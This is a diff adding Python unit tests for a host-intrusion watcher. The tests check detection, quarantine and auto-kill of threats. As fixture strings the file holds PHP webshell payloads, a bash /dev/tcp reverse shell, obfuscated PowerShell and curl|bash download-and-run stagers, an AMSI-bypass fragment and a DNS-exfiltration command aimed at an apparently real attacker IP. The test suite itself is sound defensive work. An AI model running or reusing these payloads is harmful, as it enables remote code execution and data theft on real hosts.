@@ -1,0 +1,278 @@
+#!/usr/bin/env python3
+"""Unit tests for security_watcher.py (detection, quarantine, auto-kill, FIM)."""
+
+from __future__ import annotations
+
+import tempfile
+import unittest
+from pathlib import Path
+from unittest import mock
+
+import security_watcher as sw
+
+
+class TestSecurityWatcher(unittest.TestCase):
+    def test_detect_double_ext_dangerous_ext_polyglot_and_webshell(self) -> None:
+        with tempfile.TemporaryDirectory() as tmpdir:
+            tmp = Path(tmpdir)
+
+            # 1. Double extension .php.xlsx
+            f1 = tmp / "invoice.php.xlsx"
+            f1.write_text("dummy", encoding="utf-8")
+            t1 = sw.inspect_file_for_threat(f1)
+            self.assertIsNotNone(t1)
+            self.assertEqual(t1[0], "DOUBLE-EXTENSION BACKDOOR")
+
+            # 2. Dangerous extension .exe / .bat / .aspx
+            for ext in (".exe", ".bat", ".aspx", ".ps1"):
+                fx = tmp / f"dropper{ext}"
+                fx.write_bytes(b"hello")
+                tx = sw.inspect_file_for_threat(fx)
+                self.assertIsNotNone(tx, f"Expected threat for {ext}")
+                self.assertEqual(tx[0], "EKSTENSI BERBAHAYA")
+
+            # 3. Disguised PHP inside normal .xlsx filename (polyglot)
+            f3 = tmp / "report.xlsx"
+            f3.write_bytes(b"<?php system($_GET['c']); ?>")
+            t3 = sw.inspect_file_for_threat(f3)
+            self.assertIsNotNone(t3)
+            self.assertIn("PHP DI DOKUMEN", t3[0])
+
+            # 4. Disguised Windows EXE inside .jpg
+            f4 = tmp / "avatar.jpg"
+            f4.write_bytes(b"MZ\x90\x00\x03\x00\x00\x00fakepe")
+            t4 = sw.inspect_file_for_threat(f4)
+            self.assertIsNotNone(t4)
+            self.assertIn("EXE TERSEMBUNYI", t4[0])
+
+            # 5. PHP webshell signature inside .php
+            f5 = tmp / "cache.php"
+            f5.write_bytes(b"<?php eval(base64_decode('cGhwaW5mbygpOw==')); ?>")
+            t5 = sw.inspect_file_for_threat(f5)
+            self.assertIsNotNone(t5)
+            self.assertEqual(t5[0], "SIGNATURE WEBSHELL / RCE")
+
+            # 6. Node2Shell pattern inside .js
+            f6 = tmp / "route.js"
+            f6.write_bytes(b"const cp = require('child_process'); cp.exec(req.query.cmd);")
+            t6 = sw.inspect_file_for_threat(f6)
+            self.assertIsNotNone(t6)
+            self.assertEqual(t6[0], "SIGNATURE WEBSHELL / RCE")
+
+            # 7. Clean normal PHP & clean normal PNG -> None
+            clean_php = tmp / "index.php"
+            clean_php.write_bytes(b"<?php echo 'Hello World'; ?>")
+            self.assertIsNone(sw.inspect_file_for_threat(clean_php))
+
+            clean_png = tmp / "logo.png"
+            clean_png.write_bytes(b"\x89PNG\r\n\x1a\nnormalpngdata")
+            self.assertIsNone(sw.inspect_file_for_threat(clean_png))
+
+    def test_quarantine_file_reversible_and_chmod_000(self) -> None:
+        with tempfile.TemporaryDirectory() as tmpdir:
+            tmp = Path(tmpdir)
+            bad = tmp / "shell.php.xlsx"
+            bad.write_bytes(b"<?php eval(base64_decode('abc')); ?>")
+            qdir = tmp / "quarantine"
+
+            ok, status, qpath, fsha = sw.quarantine_file(bad, qdir, "test")
+            self.assertTrue(ok)
+            self.assertIn("AUTO-KARANTINA", status)
+            self.assertEqual(len(fsha), 64)
+            self.assertFalse(bad.exists())
+            qp = Path(qpath)
+            self.assertTrue(qp.exists())
+            self.assertEqual(qp.stat().st_mode & 0o777, 0o000)
+            self.assertTrue((qdir / "manifest.jsonl").is_file())
+            # Restore permissions so TemporaryDirectory cleanup succeeds cleanly
+            qp.chmod(0o600)
+
+    def test_classify_process_revshell_miner_tmp_and_rce(self) -> None:
+        by_pid = {
+            "100": {"pid": "100", "ppid": "1", "user": "www-data", "comm": "php-fpm7.4", "args": "php-fpm", "exe": "/usr/sbin/php-fpm"},
+        }
+
+        # Reverse shell -> auto_kill=True
+        p_rev = {"pid": "201", "ppid": "1", "user": "sysadmin", "comm": "bash", "args": "bash -i >& /dev/tcp/203.0.113.1/4444 0>&1", "exe": "/usr/bin/bash"}
+        f_rev = sw.classify_process(p_rev, by_pid)
+        self.assertIsNotNone(f_rev)
+        self.assertTrue(f_rev["auto_kill"])
+        self.assertEqual(f_rev["category"], "REVERSE SHELL / RCE")
+
+        # Crypto miner -> auto_kill=True
+        p_min = {"pid": "202", "ppid": "1", "user": "sysadmin", "comm": "kworker", "args": "./xmrig -o stratum+tcp://pool.example:3333", "exe": "/tmp/xmrig"}
+        f_min = sw.classify_process(p_min, by_pid)
+        self.assertIsNotNone(f_min)
+        self.assertTrue(f_min["auto_kill"])
+        self.assertEqual(f_min["category"], "CRYPTO-MINER")
+
+        # Illegal binary from /dev/shm -> auto_kill=True
+        p_shm = {"pid": "203", "ppid": "1", "user": "sysadmin", "comm": "agent", "args": "/dev/shm/.x", "exe": "/dev/shm/.x"}
+        f_shm = sw.classify_process(p_shm, by_pid)
+        self.assertIsNotNone(f_shm)
+        self.assertTrue(f_shm["auto_kill"])
+
+        # Legitimate remotion helper in /tmp -> None (whitelisted!)
+        p_ok = {"pid": "204", "ppid": "1", "user": "sysadmin", "comm": "chrome", "args": "/tmp/remotion-v4/chrome", "exe": "/tmp/remotion-v4/chrome"}
+        self.assertIsNone(sw.classify_process(p_ok, by_pid))
+
+        # Web RCE (php-fpm spawning bash) -> alert (auto_kill=False)
+        p_rce = {"pid": "205", "ppid": "100", "user": "www-data", "comm": "bash", "args": "bash -c id", "exe": "/usr/bin/bash"}
+        f_rce = sw.classify_process(p_rce, by_pid)
+        self.assertIsNotNone(f_rce)
+        self.assertEqual(f_rce["category"], "WEB RCE (SHELL SPAWN)")
+        self.assertFalse(f_rce["auto_kill"])
+
+    def test_fim_detects_modified_authorized_keys(self) -> None:
+        cfg = sw.get_sec_config()
+        state = {"initialized": True, "fim_hashes": {"ssh_authorized_keys": "aaa", "user_crontab": "bbb"}}
+        with (
+            mock.patch.object(sw, "snapshot_persistence_hashes", return_value={"ssh_authorized_keys": "zzz", "user_crontab": "bbb"}),
+            mock.patch.object(sw.monitor, "send_telegram", return_value=True),
+        ):
+            alerts = sw.check_persistence(cfg, state, dry_run=False)
+            self.assertEqual(len(alerts), 1)
+            self.assertIn("ssh_authorized_keys (DIMODIFIKASI)", alerts[0])
+            self.assertEqual(state["fim_hashes"]["ssh_authorized_keys"], "zzz")
+
+    def test_web_attack_sqli_rce_traversal_parser(self) -> None:
+        logs = [
+            '198.51.100.88 - - [19/Dec/2026:00:50:01 +0800] "GET /login.php?id=1%27+UNION+SELECT+1,2 HTTP/1.1" 200 512',
+            '198.51.100.88 - - [19/Dec/2026:00:50:02 +0800] "POST /api?x=__proto__&c=child_process HTTP/1.1" 403 128',
+            '198.51.100.88 - - [19/Dec/2026:00:50:03 +0800] "GET /../../etc/passwd HTTP/1.1" 404 64',
+            '100.93.214.27 - - [19/Dec/2026:00:50:04 +0800] "GET /index.php HTTP/1.1" 200 1024',
+        ]
+        res = sw.analyze_web_log_lines(logs)
+        self.assertIn("198.51.100.88", res)
+        self.assertNotIn("100.93.214.27", res)
+        self.assertEqual(res["198.51.100.88"]["hits"], 3)
+        self.assertIn("SQL Injection", res["198.51.100.88"]["categories"])
+        self.assertIn("RCE / React2Shell / Node2Shell / Stager", res["198.51.100.88"]["categories"])
+        self.assertIn("Path Traversal / LFI", res["198.51.100.88"]["categories"])
+
+    def test_deobfuscation_anti_dropper_and_dns_exfil(self) -> None:
+        by_pid: dict = {}
+
+        # 1. Exact obfuscated PowerShell DownloadFile payload from real-world incident
+        ps_dl = (
+            """/c powershell -NoP -Command "try{ $t='System.Net.' + 'Web' + 'Client'; """
+            """$u='ht' + 'tp://84.200.89.62/p/' + 'client_' + 'poly.exe'; """
+            """$mn='Down' + 'load' + 'File'; nslookup racestart.elosrce.zmim.cc 84.200.89.62 }" """
+        )
+        f1 = sw.classify_process(
+            {"pid": "501", "ppid": "1", "user": "sysadmin", "comm": "pwsh", "args": ps_dl, "exe": "/usr/bin/pwsh"},
+            by_pid,
+        )
+        self.assertIsNotNone(f1)
+        self.assertTrue(f1["auto_kill"])
+        self.assertEqual(f1["category"], "DOWNLOAD-EXEC STAGER / DROPPER")
+
+        # 2. Exact obfuscated AMSI bypass payload ('Amsi'+'Utils')
+        ps_amsi = """powershell -NoP -Command "$a=[Ref].Assembly.GetType('System.Management.Automation.'+'Amsi'+'Utils')" """
+        f2 = sw.classify_process(
+            {"pid": "502", "ppid": "1", "user": "sysadmin", "comm": "pwsh", "args": ps_amsi, "exe": "/usr/bin/pwsh"},
+            by_pid,
+        )
+        self.assertIsNotNone(f2)
+        self.assertTrue(f2["auto_kill"])
+
+        # 3. Linux curl|bash stager with quote-split obfuscation (c''url + $IFS)
+        lin_dl = "c''url${IFS}-fsSL${IFS}http://84.200.89.62/p/x.sh | bash"
+        f3 = sw.classify_process(
+            {"pid": "503", "ppid": "1", "user": "sysadmin", "comm": "sh", "args": lin_dl, "exe": "/bin/sh"},
+            by_pid,
+        )
+        self.assertIsNotNone(f3)
+        self.assertTrue(f3["auto_kill"])
+        self.assertEqual(f3["category"], "DOWNLOAD-EXEC STAGER / DROPPER")
+
+        # 4. DNS exfiltration to foreign attacker IP -> auto_kill
+        dns_bad = "nslookup racestart.elosrce.zmim.cc 84.200.89.62"
+        f4 = sw.classify_process(
+            {"pid": "504", "ppid": "1", "user": "sysadmin", "comm": "nslookup", "args": dns_bad, "exe": "/usr/bin/nslookup"},
+            by_pid,
+        )
+        self.assertIsNotNone(f4)
+        self.assertTrue(f4["auto_kill"])
+        self.assertEqual(f4["category"], "DNS EXFILTRATION / C2 CALLBACK")
+
+        # 5. Normal nslookup against 8.8.8.8 AND uvicorn `--host 0.0.0.0` -> clean (no false positive!)
+        dns_ok = "nslookup google.com 8.8.8.8"
+        self.assertIsNone(
+            sw.classify_process(
+                {"pid": "505", "ppid": "1", "user": "sysadmin", "comm": "nslookup", "args": dns_ok, "exe": "/usr/bin/nslookup"},
+                by_pid,
+            )
+        )
+        uvicorn_ok = "/usr/local/bin/python /usr/local/bin/uvicorn app.main:app --host 0.0.0.0 --port 9001"
+        self.assertIsNone(
+            sw.classify_process(
+                {"pid": "506", "ppid": "1", "user": "root", "comm": "uvicorn", "args": uvicorn_ok, "exe": "/usr/local/bin/python"},
+                by_pid,
+            )
+        )
+
+        # 6. Obfuscated PowerShell RCE probe in web access log
+        web_probe = [
+            '84.200.89.62 - - [19/Dec/2026:08:25:00 +0800] "GET /api?cmd=powershell+-NoP+%27Down%27%2B%27load%27%2B%27File%27 HTTP/1.1" 400 120'
+        ]
+        wres = sw.analyze_web_log_lines(web_probe)
+        self.assertIn("84.200.89.62", wres)
+        self.assertIn("RCE / React2Shell / Node2Shell / Stager", wres["84.200.89.62"]["categories"])
+
+    def test_privesc_and_rogue_docker_and_new_port(self) -> None:
+        lines = [
+            "2026-12-19T00:50:00+08:00 test-server sudo: www-data : user NOT in sudoers ; TTY=pts/0 ; COMMAND=/bin/sh",
+            "2026-12-19T00:50:05+08:00 test-server useradd[999]: new user: name=backdoor, UID=1005",
+        ]
+        evs = sw.analyze_privesc_lines(lines)
+        self.assertEqual(len(evs), 2)
+        self.assertEqual(evs[0]["type"], "USER NOT IN SUDOERS")
+        self.assertEqual(evs[1]["type"], "USER BARU DIBUAT")
+
+        # Rogue malicious Docker container detection -> MUST auto-pause!
+        cfg = sw.get_sec_config()
+        state = {"initialized": True, "known_containers": {"nginx": "nginx:alpine"}}
+        with (
+            mock.patch.object(sw, "get_running_containers_map", return_value={"nginx": "nginx:alpine", "evil": "xmrig-miner:latest"}),
+            mock.patch.object(sw, "inspect_container_risk", return_value=["image/nama crypto-miner"]),
+            mock.patch.object(sw, "pause_docker_container", return_value=(True, "CONTAINER PAUSED (evil) ✅")) as m_pause,
+            mock.patch.object(sw.monitor, "send_telegram", return_value=True),
+        ):
+            alerts = sw.check_docker_rogue(cfg, state, dry_run=False)
+            self.assertEqual(len(alerts), 1)
+            self.assertIn("evil", alerts[0])
+            self.assertIn("OTOMATIS DI-PAUSE", alerts[0])
+            m_pause.assert_called_once_with("evil")
+
+        # Outbound C2 socket -> MUST auto-kill!
+        c2_state = {"initialized": True, "known_listen_ports": [22, 8080], "alerted_net": {}}
+        with (
+            mock.patch.object(
+                sw,
+                "inspect_outbound_c2_sockets",
+                return_value=[{"reason": "shell outbound", "local": "10.0.0.1:50000", "remote": "203.0.113.7:4444", "remote_ip": "203.0.113.7", "comm": "bash", "pid": "77777"}],
+            ),
+            mock.patch.object(sw, "try_kill_process", return_value=(True, "AUTO-KILLED (SIGKILL) ✅", None)) as m_kill,
+            mock.patch.object(sw, "get_listening_tcp_ports", return_value=[22, 8080]),
+            mock.patch.object(sw.monitor, "send_telegram", return_value=True),
+        ):
+            c2_alerts = sw.check_network_c2(cfg, c2_state, dry_run=False)
+            self.assertEqual(len(c2_alerts), 1)
+            self.assertIn("AUTO-MITIGATED", c2_alerts[0])
+            m_kill.assert_called_once_with("77777")
+
+        # New unexpected listening port detection
+        net_state = {"initialized": True, "known_listen_ports": [22, 8080], "alerted_net": {}}
+        with (
+            mock.patch.object(sw, "inspect_outbound_c2_sockets", return_value=[]),
+            mock.patch.object(sw, "get_listening_tcp_ports", return_value=[22, 8080, 4444]),
+            mock.patch.object(sw.monitor, "send_telegram", return_value=True),
+        ):
+            net_alerts = sw.check_network_c2(cfg, net_state, dry_run=False)
+            self.assertEqual(len(net_alerts), 1)
+            self.assertIn("4444", net_alerts[0])
+
+
+if __name__ == "__main__":
+    unittest.main()
